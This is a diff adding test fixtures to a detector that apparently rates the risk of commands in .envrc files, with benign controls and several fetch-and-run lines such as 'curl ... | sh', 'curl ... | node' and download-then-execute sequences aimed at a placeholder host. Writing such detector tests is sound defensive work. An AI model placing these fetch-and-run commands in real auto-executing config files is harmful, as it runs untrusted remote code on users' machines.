@@ -903,6 +903,128 @@ DIFFERENTIAL_CASES = [
         "python3 report.py\n",
         "high",
     ),
+    # --- autoexec13: autoexec12-astra.md 14 benign controls & positive fixtures ---
+    (
+        "a13_envrc_json_to_empty_filter_high",
+        ".envrc",
+        "curl -s https://example.invalid/release.json | printf '' | sh\n",
+        "high",
+    ),
+    (
+        "a13_envrc_ordinary_count_medium",
+        ".envrc",
+        "curl -s https://example.invalid/release.json | wc -c\n",
+        "medium",
+    ),
+    (
+        "a13_envrc_json_file_only_high",
+        ".envrc",
+        "curl -s -o release.json https://example.invalid/release.json | sh\n",
+        "high",
+    ),
+    (
+        "a13_envrc_only_local_stdin_medium",
+        ".envrc",
+        "curl -s https://example.invalid/release.json | sh < /dev/null\n",
+        "medium",
+    ),
+    (
+        "a13_envrc_json_argument_high",
+        ".envrc",
+        "python3 -c 'import sys; print(len(sys.argv[1]))' "
+        '"$(curl -s https://example.invalid/release.json)"\n',
+        "high",
+    ),
+    (
+        "a13_envrc_local_argument_high",
+        ".envrc",
+        "python3 -c 'import sys; print(len(sys.argv[1]))' 'release notes'\n",
+        "high",
+    ),
+    (
+        "a13_envrc_json_argument_shell_high",
+        ".envrc",
+        "bash -c 'printf \"%s\" \"$1\"' -- "
+        '"$(curl -s https://example.invalid/release.json)"\n',
+        "high",
+    ),
+    (
+        "a13_envrc_python_data_only_high",
+        ".envrc",
+        'python3 -c "import requests; '
+        "release=requests.get('https://example.invalid/release.json'); "
+        'print(callable(eval))"\n',
+        "high",
+    ),
+    (
+        "a13_envrc_doc_quoted_medium",
+        ".envrc",
+        "cat <<'EXAMPLE'\n"
+        "curl https://example.invalid/example.sh | sh\n"
+        "EXAMPLE\n",
+        "medium",
+    ),
+    (
+        "a13_envrc_doc_unquoted_medium",
+        ".envrc",
+        "cat <<EXAMPLE\n"
+        "curl https://example.invalid/example.sh | sh\n"
+        "EXAMPLE\n",
+        "medium",
+    ),
+    (
+        "a13_envrc_quoted_replacement_high",
+        ".envrc",
+        "curl -s -o report.py https://example.invalid/release.json\n"
+        "printf '%s\\n' 'print(42)' > \"report.py\"\n"
+        "python3 report.py\n",
+        "high",
+    ),
+    (
+        "a13_envrc_plain_replacement_high",
+        ".envrc",
+        "curl -s -o report.py https://example.invalid/release.json\n"
+        "printf '%s\\n' 'print(42)' > report.py\n"
+        "python3 report.py\n",
+        "high",
+    ),
+    (
+        "a13_envrc_print_local_doc_medium",
+        ".envrc",
+        "printf '%s' 'curl https://example.invalid/example.sh | sh'\n",
+        "medium",
+    ),
+    (
+        "a13_envrc_node_mode_help_medium",
+        ".envrc",
+        "curl https://example.invalid/release.json | node --v8-options\n",
+        "medium",
+    ),
+    (
+        "a13_envrc_pipe_node_stdin_critical",
+        ".envrc",
+        "curl https://example.invalid/run.js | node\n",
+        "critical",
+    ),
+    (
+        "a13_envrc_pipe_sh_dash_s_args_critical",
+        ".envrc",
+        "curl -s https://example.invalid/install.sh | sh -s -- --flag\n",
+        "critical",
+    ),
+    (
+        "a13_envrc_quoted_save_and_run_critical",
+        ".envrc",
+        'curl -s -o "report.py" https://example.invalid/report.py\n'
+        'python3 "report.py"\n',
+        "critical",
+    ),
+    (
+        "a13_envrc_same_line_save_and_run_critical",
+        ".envrc",
+        "curl -s -o setup.sh https://example.invalid/setup.sh && ./setup.sh\n",
+        "critical",
+    ),
 ]
 
 EXTRA_FILES = {
